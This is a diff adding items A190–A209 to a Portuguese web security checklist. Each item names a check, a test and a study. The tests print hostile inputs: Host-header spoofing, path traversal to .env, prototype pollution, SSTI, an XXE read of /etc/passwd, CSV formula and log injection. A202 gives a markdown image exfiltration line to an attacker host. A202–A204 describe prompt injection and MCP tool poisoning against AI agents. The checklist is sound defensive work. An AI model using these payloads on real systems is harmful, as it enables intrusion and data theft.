@@ -124,3 +124,105 @@
 **O risco:** o login protege o painel, mas uma rota esquecida (relatório, exportação, página de detalhe) abre sem sessão, ou a tela esconde e a API entrega.
 **Como provar:** liste **todas** as rotas que exigem login (o arquivo de rotas é a fonte). Numa aba anônima, abra cada uma: vai para o login, e no Network nenhuma chamada devolve dado. Automatize num e2e que percorre a lista inteira.
 **Como consertar:** guarda de rota única para tudo que é privado + a proteção de verdade no servidor (RLS, auth na função). A guarda do front é conveniência; quem protege é o servidor (A2).
+
+## A · Pesquisa acadêmica 2020–2026 (acrescentados na 1.4)
+
+### A190 · Host header poisoning no link de e-mail
+**O que checar:** o link do e-mail (reset, convite, magic link) usa domínio fixo vindo da env, nunca o `Host` nem o `X-Forwarded-Host` da requisição.
+**Como provar:** pedir um reset com `Host: evil.example` (e com `X-Forwarded-Host`) → o e-mail continua apontando para o teu domínio.
+**Fonte:** Yang et al., *Poisoned by the Host* (2026). https://ieeexplore.ieee.org/abstract/document/11573413/
+
+### A191 · Web cache poisoning
+**O que checar:** a resposta cacheada não muda conforme header fora da chave do cache (`X-Forwarded-Host`, `X-Original-URL`, `X-Forwarded-Scheme`). O G183 é o caso inverso (resposta privada indo para o cache).
+**Como provar:** requisição com o header + parâmetro cache-buster; depois a URL limpa → o valor injetado não volta.
+**Fonte:** Mirheidari et al., *Cached and Confused* (USENIX Sec 2020); Hildebrand (2021), https://m10x.de/Bachelor-Thesis.pdf
+
+### A192 · HTTP request smuggling `[SELF]`
+**O que checar:** com proxy próprio na frente da app (nginx, Caddy, HAProxy → Node), os dois lados interpretam `Content-Length`/`Transfer-Encoding` igual; requisição ambígua é rejeitada; ideal HTTP/2 de ponta a ponta.
+**Como provar:** HTTP Request Smuggler (Burp) ou `smuggler.py` contra staging → nenhum desync.
+**Fonte:** Jabiyev et al., *T-Reqs* (CCS 2021). https://dl.acm.org/doi/abs/10.1145/3460120.3485384
+
+### A193 · Path traversal
+**O que checar:** nenhum caminho de arquivo montado com texto do usuário; download por ID, nunca `?file=`; nome de upload gerado pelo servidor.
+**Como provar:** `?file=../../.env`, `..%2f..%2f` e upload com nome `../../x` → recusados ou normalizados.
+**Fonte:** Akhoundali et al. (2025). https://dl.acm.org/doi/abs/10.1145/3708821.3736220
+
+### A194 · Prototype pollution
+**O que checar:** nenhum merge profundo de JSON do usuário (lodash.merge, assign recursivo, query string aninhada) sem bloquear `__proto__`, `constructor` e `prototype`; o schema rejeita chave desconhecida.
+**Como provar:** POST `{"__proto__":{"isAdmin":true}}` e `?__proto__[x]=1` → nada muda em outros objetos, chave recusada.
+**Fonte:** Shcherbakov et al., *Silent Spring* (USENIX Sec 2023). https://www.usenix.org/conference/usenixsecurity23/presentation/shcherbakov
+
+### A195 · Server-side template injection (SSTI)
+**O que checar:** texto do usuário nunca vira o *template* de e-mail, PDF ou página; entra só como *variável* de um template fixo.
+**Como provar:** `{{7*7}}`, `${7*7}` e `<%= 7*7 %>` como nome ou título → o resultado mostra o literal, nunca `49`.
+**Fonte:** Zhao et al. (USENIX Sec 2023). https://www.usenix.org/conference/usenixsecurity23/presentation/zhao-yudi
+
+### A196 · Desserialização insegura
+**O que checar:** nada de desserializar dado do cliente ou de fila externa com formato que instancia objeto (`pickle`, `node-serialize`, `yaml.load` sem safe, `unserialize`); só JSON com schema.
+**Como provar:** grep por essas funções no código e nas dependências diretas.
+**Fonte:** Sayar et al. (TOSEM 2023). https://dl.acm.org/doi/abs/10.1145/3554732
+
+### A197 · ReDoS
+**O que checar:** nenhuma regex com backtracking catastrófico (`(a+)+`, `(.*)*`) roda sobre input do usuário; todo input tem tamanho máximo antes da regex.
+**Como provar:** `recheck`/`safe-regex` no CI; 50 mil caracteres no campo validado → resposta < 100 ms.
+**Fonte:** Li et al., *ReDoSHunter* (USENIX Sec 2021). https://www.usenix.org/conference/usenixsecurity21/presentation/li-yeting
+
+### A198 · XXE em XML e documentos `[UP]`
+**O que checar:** se a app lê XML, DOCX, XLSX ou SVG no servidor, o parser tem entidades externas e DTD desligadas.
+**Como provar:** documento com `<!ENTITY x SYSTEM "file:///etc/passwd">` → nada é lido.
+**Fonte:** Lala & Kumar (2021). https://ieeexplore.ieee.org/abstract/document/9432179/
+
+### A199 · Corrida em toda ação de uso único
+**O que checar:** convite, token de reset, trial, voto, resgate e limite por plano são consumidos de forma atômica (`UPDATE … WHERE used=false RETURNING`, unique ou lock). O A7 cobre só cupom e o D38 só saldo.
+**Como provar:** 20 requisições paralelas no mesmo instante (*single-packet* no Burp, ou `Promise.all`) → só 1 passa.
+**Fonte:** Loi et al., *Race Against Time* (2026). https://iris.unica.it/handle/11584/459950
+
+### A200 · DOM XSS: link do usuário, `postMessage` e clobbering
+**O que checar:** link vindo do usuário só aceita `https:` (nada de `javascript:`/`data:`); todo listener de `message` confere `event.origin`; nada de URL lida de `location` indo direto para `fetch`/`innerHTML`/`window.location`.
+**Como provar:** site `javascript:alert(1)` no perfil → clicar não executa; `postMessage` de origem estranha → ignorado.
+**Fonte:** Khodayari & Pellegrino, *It's (DOM) Clobbering Time* (S&P 2023). https://ieeexplore.ieee.org/abstract/document/10179403/
+
+### A201 · Realtime e WebSocket: autorização por canal e origem
+**O que checar:** canais de realtime (Supabase Realtime, Socket.io, Pusher) privados e autorizados por usuário; o servidor confere `Origin` (cross-site WebSocket hijacking).
+**Como provar:** com o usuário B, assinar o canal de A → recusado; abrir o WebSocket de uma origem estranha → recusado.
+**Fonte:** Murley et al. (WWW 2021). https://dl.acm.org/doi/abs/10.1145/3442381.3450063
+
+### A202 · Saída da IA tratada como não confiável `[IA]`
+**O que checar:** a resposta do modelo é renderizada com sanitização; imagem e link externo em markdown bloqueados ou atrás de clique (uma imagem `![](https://atacante/?d=SEGREDO)` exfiltra sozinha); saída da IA nunca vai para SQL, shell, `eval` nem para URL que o servidor busca.
+**Como provar:** injeção indireta que pede uma imagem apontando para um domínio teu de teste → nenhuma requisição chega lá.
+**Fonte:** Pedro et al. (2023), https://arxiv.org/abs/2308.01990; Pegoraro et al., *The Innocent Courier* (2026), https://arxiv.org/abs/2610.01768
+
+### A203 · "Trifeta letal" no agente `[IA]`
+**O que checar:** nenhum fluxo junta ao mesmo tempo (1) acesso a dado privado, (2) leitura de conteúdo não confiável e (3) canal de saída. Com as três, corte uma ou exija aprovação humana na saída.
+**Como provar:** tabela das ferramentas de cada agente com as 3 colunas → nenhuma linha com as três sem portão humano.
+**Fonte:** Debenedetti et al., *AgentDojo* (NeurIPS 2024); Zhan et al., *InjecAgent* (ACL 2024).
+
+### A204 · Ferramentas MCP e plugins de terceiros `[IA]`
+**O que checar:** servidores MCP e plugins (no produto E no dev) de fonte conhecida, fixados por versão, com a descrição das ferramentas revisada — a descrição é vetor de injeção (*tool poisoning*).
+**Como provar:** lista dos MCPs com versão fixada + diff da descrição das ferramentas a cada atualização.
+**Fonte:** Wang et al., *MCPTox* (AAAI 2026): 36,5% de sucesso médio. https://ojs.aaai.org/index.php/AAAI/article/view/40895
+
+### A205 · ID de app, tenant ou convite usado como credencial
+**O que checar:** nenhum identificador público (app_id na URL, slug, convite reaproveitável) dá acesso ou cria conta verificada por si; identidade vem da sessão autenticada.
+**Como provar:** chamar a API trocando só o tenant_id/app_id, com outra sessão ou sem sessão → recusado.
+**Fonte:** Bhatt, *Vibe Coding and the Security Debt Crisis* (2026; caso Base44). https://maherbhatt.me/papers/vibe-coding-security-debt-crisis.pdf
+
+### A206 · Injeção de fórmula em exportação CSV/Excel `[ADM]`
+**O que checar:** toda célula exportada que começa com `=`, `+`, `-`, `@`, TAB ou CR recebe um apóstrofo antes — quem abre a exportação costuma ser o admin, que é o alvo.
+**Como provar:** cadastrar o nome `=HYPERLINK("https://example.com","x")`, exportar e abrir no Excel/Sheets → aparece como texto.
+**Fonte:** Karl et al., *Comma Separated Vulnerabilities* (WOOT 2025): nenhuma das 4 bibliotecas de CSV protege sozinha. https://www.usenix.org/conference/woot25/presentation/karl
+
+### A207 · Injeção de HTML ou link em e-mail transacional
+**O que checar:** nome de usuário, nome de time e mensagem de convite entram escapados no e-mail; ninguém usa o teu domínio de envio para mandar link arbitrário a terceiros. Complementa o P161.
+**Como provar:** time chamado `<a href="https://example.com">Clique</a>` + convite para e-mail de teste → o e-mail mostra o texto literal.
+**Fonte:** prática de pentest (sem artigo forte nas buscas).
+
+### A208 · Log injection
+**O que checar:** texto do usuário vai para o log como campo estruturado (JSON), nunca concatenado; quebra de linha e caractere de controle não forjam linhas.
+**Como provar:** login com usuário `x\n2026-01-01 INFO admin login ok` → o log mostra uma linha só, escapada.
+**Fonte:** Bhatt (2026), citando o benchmark da Veracode: só 13% das tarefas de log injection saíram seguras em código gerado por IA.
+
+### A209 · Scraping em massa e IDs sequenciais
+**O que checar:** IDs expostos não sequenciais (UUID ou id público separado); listagem pública com teto de paginação e limite por IP/conta; CAPTCHA não é a única barreira (agentes de visão resolvem CAPTCHA visual).
+**Como provar:** percorrer `/item/1…1000` e baixar a listagem em sequência → bate no limite antes de terminar.
+**Fonte:** Teoh et al., *Are CAPTCHAs still bot-hard?* (USENIX Sec 2025). https://www.usenix.org/conference/usenixsecurity25/presentation/teoh
